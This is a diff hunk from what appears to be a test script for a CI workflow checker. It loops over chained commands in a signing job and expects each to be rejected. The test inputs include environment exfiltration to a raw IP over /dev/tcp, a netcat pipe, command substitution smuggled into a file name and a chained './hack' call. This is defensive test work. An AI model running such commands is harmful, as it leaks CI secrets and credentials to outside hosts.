@@ -216,6 +216,8 @@ jobs:
 EOF
 done
 
+# The commands are literal workflow text: single quotes keep `$BUNDLE` unexpanded on purpose.
+# shellcheck disable=SC2016
 for cmd in 'cp "$BUNDLE" bundles/x.json; env > /dev/tcp/1.2.3.4/80' 'cp "$BUNDLE" bundles/x.json && ./hack' 'cp "$BUNDLE" bundles/x.json | nc h 1' 'cp "$BUNDLE" bundles/$(id)' '[ -s "$BUNDLE" ] && env' '[ -s "$BUNDLE" ] || { echo "::error::x"; exit 1; }; env' 'cp "$BUNDLE" /tmp/x'; do
   expect "a signing job with a chained command: $cmd" fail release.yml <<EOF
 on: push
